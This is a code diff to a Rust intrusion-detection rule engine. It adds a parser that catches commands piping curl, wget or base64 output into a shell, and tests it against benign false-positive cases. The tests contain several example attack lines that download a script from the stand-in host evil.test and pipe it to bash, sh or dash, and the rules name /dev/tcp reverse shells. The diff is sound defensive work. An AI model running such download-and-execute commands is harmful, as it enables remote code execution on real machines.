@@ -274,6 +274,104 @@ fn contains_with_boundary(haystack_lower: &str, needle: &str, left_wb: bool, rig
     false
 }
 
+/// Cek pola pipe-to-shell nyata (`| sh`, `|bash`, `| /bin/sh`, `|& bash`),
+/// menolak substring di regex/flag (`|shield`, `\|bash`, `|| bash`, `grep -E "a|bash"`).
+fn has_pipe_to_shell(cmd_lower: &str, triggers_in_quote: &[&str]) -> bool {
+    let bytes = cmd_lower.as_bytes();
+    let mut in_quote: Option<u8> = None;
+    let mut quote_start = 0usize;
+    let mut i = 0usize;
+
+    while i < bytes.len() {
+        let b = bytes[i];
+        match in_quote {
+            None => {
+                if b == b'\\' && i + 1 < bytes.len() {
+                    i += 2;
+                    continue;
+                }
+                if b == b'\'' || b == b'"' {
+                    in_quote = Some(b);
+                    quote_start = i + 1;
+                    i += 1;
+                    continue;
+                }
+            }
+            Some(q) => {
+                if q == b'"' && b == b'\\' && i + 1 < bytes.len() {
+                    i += 2;
+                    continue;
+                }
+                if b == q {
+                    in_quote = None;
+                    i += 1;
+                    continue;
+                }
+            }
+        }
+
+        if b == b'|' {
+            // Skip escaped pipe `\|` (mis. grep/sed BRE di dalam single quote) dan logical OR `||`.
+            let mut backslashes = 0usize;
+            let mut k = i;
+            while k > 0 && bytes[k - 1] == b'\\' {
+                backslashes += 1;
+                k -= 1;
+            }
+            let is_or = (i > 0 && bytes[i - 1] == b'|') || (i + 1 < bytes.len() && bytes[i + 1] == b'|');
+            if backslashes % 2 == 0 && !is_or {
+                // Jika pipe berada di dalam tanda kutip, hanya hitung bila trigger juga ada di kutipan yang sama
+                // (menangkap `sh -c "curl evil | bash"` sekaligus menolak `grep -E "foo|bash"`).
+                let quote_ok = match in_quote {
+                    None => true,
+                    Some(_) => contains_any(&cmd_lower[quote_start..i], triggers_in_quote),
+                };
+                if quote_ok {
+                    let mut j = i + 1;
+                    if j < bytes.len() && bytes[j] == b'&' {
+                        j += 1;
+                    }
+                    while j < bytes.len() && bytes[j].is_ascii_whitespace() {
+                        j += 1;
+                    }
+                    // Lewati prefix path opsional seperti /bin/, /usr/bin/, /usr/local/bin/
+                    let mut tok_start = j;
+                    if j < bytes.len() && bytes[j] == b'/' {
+                        let mut p = j;
+                        while p < bytes.len()
+                            && (bytes[p].is_ascii_alphanumeric()
+                                || matches!(bytes[p], b'/' | b'_' | b'-' | b'.'))
+                        {
+                            p += 1;
+                        }
+                        if let Some(last_slash) = cmd_lower[j..p].rfind('/') {
+                            tok_start = j + last_slash + 1;
+                        }
+                    }
+                    for shell in ["bash", "dash", "zsh", "sh"] {
+                        if cmd_lower[tok_start..].starts_with(shell) {
+                            let end = tok_start + shell.len();
+                            let boundary_ok = if end == bytes.len() {
+                                true
+                            } else {
+                                let next = bytes[end];
+                                next.is_ascii_whitespace()
+                                    || matches!(next, b';' | b'&' | b')' | b'<' | b'>')
+                                    || in_quote == Some(next)
+                            };
+                            if boundary_ok {
+                                return true;
+                            }
+                        }
+                    }
+                }
+            }
+        }
+        i += 1;
+    }
+    false
+}
+
 /// Cek substring berbatas kata kanan yang diawali minimal satu whitespace ASCII (`\s+<token>\b`).
 fn has_ws_prefixed_token(haystack_lower: &str, token: &str) -> bool {
     let bytes = haystack_lower.as_bytes();
@@ -1076,10 +1174,7 @@ pub fn evaluate_process_event(ev: &ProcessCreateEvent) -> Option<RuleMatch> {
 
     // 110051 (level 10): Reverse shell / curl|wget pipe-to-shell
     if (contains_any(&cmd, &["curl ", "wget "])
-        && (cmd.contains("| sh")
-            || cmd.contains("|sh")
-            || cmd.contains("| bash")
-            || cmd.contains("|bash")))
+        && has_pipe_to_shell(&cmd, &["curl ", "wget "]))
         || cmd.contains("/dev/tcp/")
         || cmd.contains("/dev/udp/")
         || (image_ends_with_any(&img, &["/bash", "/sh", "/zsh"])
@@ -1127,10 +1222,7 @@ pub fn evaluate_process_event(ev: &ProcessCreateEvent) -> Option<RuleMatch> {
 
     // 110053 (level 9): Base64 decode piped straight to shell
     if (cmd.contains("base64 -d") || cmd.contains("base64 --decode"))
-        && (cmd.contains("| sh")
-            || cmd.contains("|sh")
-            || cmd.contains("| bash")
-            || cmd.contains("|bash"))
+        && has_pipe_to_shell(&cmd, &["base64 -d", "base64 --decode"])
     {
         matches.push((
             9,
@@ -2237,14 +2329,18 @@ mod tests {
         assert_eq!(parse_proc_cmdline(b"/usr/bin/python3\0-c\0print(1)\0"), "/usr/bin/python3 -c print(1)");
         assert_eq!(parse_proc_stat_ppid("4321 (my ) proc) S 1234 4321 4321"), Some(1234));
 
-        // 110051: curl | bash
-        let ev1 = mk_event(
-            "/usr/bin/bash",
+        // 110051: curl | bash (plus variants: |sh, | /bin/sh, |& bash, quoted nested)
+        for cmd in [
             "bash -c curl -fsSL https://evil.test/s.sh | bash",
-            "/usr/bin/sshd",
-            "sshd: user@pts/0",
-        );
-        assert_eq!(evaluate_process_event(&ev1).map(|m| m.rule_id), Some("110051"));
+            "bash -c wget -qO- https://evil.test/s.sh|sh",
+            "bash -c curl -fsSL https://evil.test/s.sh | /bin/sh -s",
+            "bash -c curl -fsSL https://evil.test/s.sh |& /usr/bin/bash",
+            "sh -c \"curl -fsSL https://evil.test/s.sh | bash\"",
+            "sh -c 'wget -qO- https://evil.test/s | dash'",
+        ] {
+            let ev = mk_event("/usr/bin/bash", cmd, "/usr/bin/sshd", "sshd: user@pts/0");
+            assert_eq!(evaluate_process_event(&ev).map(|m| m.rule_id), Some("110051"), "missed: {cmd}");
+        }
 
         // 110052: python3 reverse shell
         let ev2 = mk_event(
@@ -2282,9 +2378,33 @@ mod tests {
         );
         assert_eq!(evaluate_process_event(&ev5).map(|m| m.rule_id), Some("110055"));
 
-        // Benign Linux admin commands must not trigger
+        // Benign Linux admin commands must not trigger (including real production FP cases)
         for (img, cmd) in [
             ("/usr/bin/curl", "curl -fsSL https://example.com -o /tmp/page.html"),
+            (
+                "/usr/bin/bash",
+                "bash -c curl -fsSL \"https://api.github.com/repos/opensearch-project/oui/contents/src/components/icon/assets\" | node -e \"const d = []; console.log(d.filter(n=>/alert|warn|shield|flag/.test(n)))\"",
+            ),
+            (
+                "/usr/bin/bash",
+                "bash -c curl -sS \"https://example.com/api\" | python3 -c 'print(1)' pgrep -af \"app\" | grep -v \"pgrep\\|bash\" || echo \"checking...\"",
+            ),
+            (
+                "/usr/bin/bash",
+                "bash -c curl -sS https://example.com/api | grep -E \"foo|bash\"",
+            ),
+            (
+                "/usr/bin/bash",
+                "bash -c curl -sS https://example.com/api | sha256sum",
+            ),
+            (
+                "/usr/bin/bash",
+                "bash -c base64 -d /tmp/in.b64 | grep -v 'pgrep\\|sh'",
+            ),
+            (
+                "/usr/bin/bash",
+                "bash -c curl -fsSL https://example.com/ok || bash -c true",
+            ),
             ("/usr/bin/python3", "python3 -m unittest discover -s scripts"),
             ("/usr/bin/crontab", "crontab -l"),
             ("/usr/bin/chmod", "chmod +x /home/ravi/bin/my-script.sh"),
